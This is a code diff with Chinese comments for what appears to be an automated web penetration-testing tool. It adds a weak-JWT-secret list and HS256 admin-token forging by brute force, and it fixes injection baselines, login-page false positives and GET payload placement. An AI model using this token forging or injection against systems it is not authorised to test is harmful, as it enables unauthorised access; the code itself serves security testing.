@@ -16,6 +16,13 @@ from app.tools.base import ExecutionContext
 
 logger = logging.getLogger(__name__)
 
+# 修复(C9): JWT HS256 弱密钥爆破的常见密钥列表(forge_token 工具使用)
+_COMMON_JWT_SECRETS: list[str] = [
+    "secret", "password", "123456", "admin", "key", "jwt_secret",
+    "changeit", "your-secret-key", "test", "qwerty", "secret_key",
+    "supersecret", "token", "abc123", "123456789",
+]
+
 
 class ActionType(str, Enum):
     # 侦察类
@@ -655,8 +662,14 @@ async def _execute_batch_inject(params: dict, context: ExecutionContext, registr
     tool = registry.get("http_request")
     form_fields = params.get("form_fields") or []
     # Baseline — 使用中性参数值, 而非裸 URL (裸 URL 可能返回不同页面)
-    baseline_url = _build_inject_url(url, param, "1", method, form_fields=form_fields)["url"]
-    baseline = await tool.execute({"url": baseline_url, "method": method}, context)
+    baseline_info = _build_inject_url(url, param, "1", method, form_fields=form_fields)
+    # 修复(C6): POST 基线必须带完整 body(此前只取 ["url"], 基线是空 body POST,
+    # 注入是带参数 POST → 所有载荷都产生假异常)。GET 场景无 body 字段, 行为不变。
+    baseline_params = {"url": baseline_info["url"], "method": method}
+    if baseline_info.get("body"):
+        baseline_params["body"] = baseline_info["body"]
+        baseline_params["content_type"] = baseline_info.get("content_type")
+    baseline = await tool.execute(baseline_params, context)
     bl_status = baseline.get("status_code", 0)
     baseline_body = baseline.get("body", "") or ""
     bl_len = len(baseline_body)
@@ -1168,8 +1181,22 @@ async def _execute_no_auth(params: dict, context: ExecutionContext, registry) ->
     is_sensitive = any(_re.search(p, url, _re.IGNORECASE) for p in _SENSITIVE)
     is_non_sensitive = any(_re.search(p, url, _re.IGNORECASE) for p in _NON_SENSITIVE)
 
+    # 修复(C7): 登录页特征排除 — /admin 等敏感路径返回的若只是登录页
+    # (含 login/sign in/password 等特征), 说明需要认证, 非绕过。
+    _body_lower = body.lower()
+    _login_hints = ["login", "sign in", "signin", "password", "username",
+                    "请输入密码", "登录", "user name", "log in"]
+    _is_login_page = status == 200 and any(h in _body_lower for h in _login_hints)
+    # logout/欢迎语说明已进入认证态(非登录页)
+    if _is_login_page and ("logout" in _body_lower or "welcome" in _body_lower
+                           or "dashboard" in _body_lower):
+        _is_login_page = False
+
     if status == 200 and len(body) > 100:
-        if is_sensitive and not is_non_sensitive:
+        if _is_login_page:
+            obs.summary = f"端点返回登录页 (需要认证, 非绕过): {url}"
+            obs.new_facts.append(f"登录页而非绕过 (敏感端点): {url}")
+        elif is_sensitive and not is_non_sensitive:
             obs.vuln_confirmed = True
             obs.severity = "high"
             obs.finding = {"type": "auth_bypass", "evidence": f"敏感端点无认证访问: {url}", "url": url}
@@ -1277,6 +1304,24 @@ async def _execute_forge_token(params: dict, context: ExecutionContext, registry
         forged_tokens.append(f"{header}.{payload}.")
     elif technique == "empty_password":
         forged_tokens.append("admin")
+    elif technique in ("hs256_bruteforce", "weak_secret", ""):
+        # 修复(C9): HS256 弱密钥爆破 — 用常见密钥对 admin JWT 签名,
+        # 命中 200 即确认。原实现仅 alg:none + 裸字符串"admin"。
+        # 签名实现: header.payload.signature (HMAC-SHA256)
+        import hmac
+        import hashlib
+        _header = base64.urlsafe_b64encode(
+            json_mod.dumps({"alg": "HS256", "typ": "JWT"}).encode()
+        ).rstrip(b"=").decode()
+        _payload = base64.urlsafe_b64encode(
+            json_mod.dumps({"sub": "admin", "role": "admin", "iat": 0}).encode()
+        ).rstrip(b"=").decode()
+        _signing_input = f"{_header}.{_payload}".encode()
+        for _secret in _COMMON_JWT_SECRETS:
+            _sig = base64.urlsafe_b64encode(
+                hmac.new(_secret.encode(), _signing_input, hashlib.sha256).digest()
+            ).rstrip(b"=").decode()
+            forged_tokens.append(f"{_header}.{_payload}.{_sig}")
 
     obs = Observation(success=True, tool_call={"tool": "http_request", "params": {"forge_token": technique}})
 
@@ -1318,8 +1363,15 @@ async def _execute_extract_data(params: dict, context: ExecutionContext, registr
 
     tool = registry.get("http_request")
     req_params = {"url": url, "method": method, "follow_redirects": False}
+    # 修复(C8): GET 请求带 body 会被服务器忽略, payload 从不进入参数。
+    # GET → payload 注入 query 参数(q=); POST → 保留 body 注入。
     if payload:
-        req_params["body"] = payload
+        if method.upper() == "GET":
+            from urllib.parse import urlencode as _ue
+            separator = "&" if "?" in url else "?"
+            req_params["url"] = f"{url}{separator}q={_ue(payload)}"
+        else:
+            req_params["body"] = payload
 
     result = await tool.execute(req_params, context)
     body = result.get("body", "") or ""
